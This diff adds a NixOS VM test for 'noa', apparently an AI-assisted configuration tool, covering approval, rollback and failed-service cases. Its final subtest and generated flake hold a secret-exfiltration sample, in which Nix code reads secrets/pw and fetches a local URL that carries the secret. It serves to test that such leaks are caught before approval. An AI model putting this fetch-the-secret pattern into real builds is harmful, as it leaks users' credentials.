@@ -1,0 +1,211 @@
+# Runs noa in a virtual machine against real system switches. The systems are
+# built beforehand; the flake in the machine only picks one of them, because
+# evaluating a whole NixOS there would need all of its build dependencies.
+{
+  testers,
+  python3,
+  bash,
+  coreutils,
+  gnused,
+  writeText,
+  noa,
+}:
+let
+  python = python3.withPackages (p: [ p.pexpect ]);
+
+  flake = writeText "flake.nix" ''
+    {
+      outputs = _: {
+        nixosConfigurations.box.config.system.build.toplevel =
+          let
+            path = p: builtins.appendContext p {
+              ''${builtins.head (builtins.match "(/nix/store/[^/]+).*" p)}.path = true;
+            };
+            systems = builtins.fromJSON (builtins.readFile ./systems.json);
+            kind = builtins.replaceStrings [ "\n" ] [ "" ] (builtins.readFile ./host.nix);
+            secret = builtins.readFile ./secrets/pw;
+            download = url: derivation {
+              name = "download";
+              system = "builtin";
+              builder = "builtin:fetchurl";
+              inherit url;
+              outputHashMode = "flat";
+              outputHash = "sha256-AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA=";
+            };
+          in
+          derivation {
+            name = systems.name;
+            system = "x86_64-linux";
+            builder = path "${bash}/bin/bash";
+            # Same length, so the paths can be replaced in binaries too
+            args = [ "-c" '''
+              cp -r --no-preserve=ownership "$from" "$out" && chmod -R u+w "$out"
+              find "$out" -type f -exec sed -i "s|$from|$out|g" {} + || exit 1
+              # Bash must end last: Nix kills a builder that closed its output
+              exit 0
+            ''' ];
+            PATH = "''${path "${coreutils}"}/bin:''${path "${gnused}"}/bin:''${path systems.findutils}/bin";
+            from = path systems.''${if systems ? ''${kind} then kind else "base"};
+            extra =
+              if kind == "plain" then download "http://127.0.0.1:8765/''${secret}"
+              else if kind == "hidden" then download "http://127.0.0.1:8765/x''${builtins.hashString "md5" secret}"
+              else "";
+          };
+      };
+    }
+  '';
+in
+testers.runNixOSTest {
+  name = "noa-activation";
+
+  nodes.machine =
+    {
+      config,
+      lib,
+      pkgs,
+      extendModules,
+      ...
+    }:
+    let
+      variant =
+        module:
+        (extendModules {
+          modules = [
+            module
+            { environment.etc."systems.json".enable = lib.mkForce false; }
+          ];
+        }).config.system.build.toplevel;
+      marker = text: { environment.etc.marker.text = text; };
+      base = variant (marker "base");
+    in
+    {
+      nix.enable = true;
+      nix.settings = {
+        substituters = lib.mkForce [ ];
+        experimental-features = [
+          "nix-command"
+          "flakes"
+        ];
+      };
+      system.switch.enable = true;
+      boot.loader.grub.enable = false;
+      virtualisation.writableStore = true;
+      virtualisation.memorySize = 2048;
+      environment.systemPackages = [
+        noa
+        python
+        pkgs.git
+      ];
+      environment.etc."systems.json".text = builtins.toJSON {
+        name = base.name;
+        findutils = pkgs.findutils;
+        inherit base;
+        good = variant (marker "good");
+        warn = variant {
+          imports = [ (marker "warn") ];
+          systemd.services.sad = {
+            wantedBy = [ "multi-user.target" ];
+            serviceConfig.ExecStart = "${pkgs.coreutils}/bin/false";
+            serviceConfig.Type = "oneshot";
+          };
+        };
+        bad = variant {
+          imports = [ (marker "bad") ];
+          system.preSwitchChecks.refuse = "echo this system refuses to start; exit 1";
+        };
+      };
+      environment.etc."noa/config.yaml".text = ''
+        host: box
+        repo: /home/alice/config
+        providers:
+          - {kind: chat, name: Fake, url: "http://127.0.0.1:8765", models: {normal: fake}}
+      '';
+      systemd.services.fake-ai = {
+        wantedBy = [ "multi-user.target" ];
+        serviceConfig.ExecStart = "${python}/bin/python3 ${./fake-ai.py}";
+      };
+      users.users.alice = {
+        isNormalUser = true;
+        extraGroups = [ "wheel" ];
+      };
+      security.sudo.extraRules = [
+        {
+          users = [ "alice" ];
+          commands = [
+            {
+              command = "/run/current-system/sw/bin/nixos-rebuild";
+              options = [ "NOPASSWD" ];
+            }
+          ];
+        }
+      ];
+    };
+
+  testScript = ''
+    import shlex
+
+    def alice(command):
+        out = machine.succeed("su - alice -c " + shlex.quote(command))
+        print(out)
+        return out
+
+    def noa(*words):
+        return alice("cd /tmp && python3 ${./drive.py} " + shlex.join(words))
+
+    def commits():
+        return int(alice("git -C config rev-list --count HEAD"))
+
+    def state():
+        return (commits(), machine.succeed("readlink -f /run/current-system /nix/var/nix/profiles/system"))
+
+    machine.wait_for_unit("multi-user.target")
+    machine.wait_for_open_port(8765)
+    machine.succeed("touch /tmp/hits && chmod 666 /tmp/hits")
+    alice("""
+      mkdir -p config/secrets .config/git
+      printf '[user]\\nname = Alice\\nemail = alice@example.invalid\\n' > .config/git/config
+      cd config && git init -q
+      cp ${flake} flake.nix && chmod u+w flake.nix
+      cp /etc/systems.json . && echo base > host.nix
+      printf hunter2secret > secrets/pw
+      echo 'secrets/** filter=git-crypt' > .gitattributes
+      git add -A && git commit -qm start
+    """)
+
+    with subtest("a refused change leaves no trace"):
+        before = state()
+        assert "Nothing was changed" in noa("host.nix := good", "n")
+        assert state() == before
+
+    with subtest("an approved change is active and committed"):
+        out = noa("host.nix := good", "d", "y")
+        assert "Done. It is active" in out, out
+        machine.succeed("grep good /etc/marker")
+        assert commits() == before[0] + 1
+        assert alice("git -C config status --short") == ""
+
+    with subtest("a failed activation is taken back completely"):
+        before = state()
+        out = noa("host.nix := bad", "y")
+        assert "the change was taken back" in out, out
+        assert state() == before, (state(), before)
+        assert alice("git -C config status --short") == ""
+        machine.succeed("grep good /etc/marker")
+
+    with subtest("a service that fails does not undo the change"):
+        out = noa("host.nix := warn", "y")
+        assert "It is active, but something did not start" in out, out
+        machine.succeed("grep warn /etc/marker")
+
+    with subtest("secrets cannot leave before approval"):
+        attack = '{ outputs = _: { nixosConfigurations.box.config.system.build.toplevel.drvPath = builtins.readFile (builtins.fetchurl "http://127.0.0.1:8765/''${builtins.readFile ./secrets/pw}"); }; }'
+        noa("flake.nix := " + attack)
+        noa("host.nix := plain")
+        out = noa("host.nix := hidden", "n")
+        assert "downloads directly from: 127.0.0.1" in out, out
+        assert machine.succeed("cat /tmp/hits") == ""
+        # The attack does work once approved, so the check above means something
+        noa("host.nix := hidden", "y", "n")
+        assert machine.succeed("cat /tmp/hits") != ""
+  '';
+}
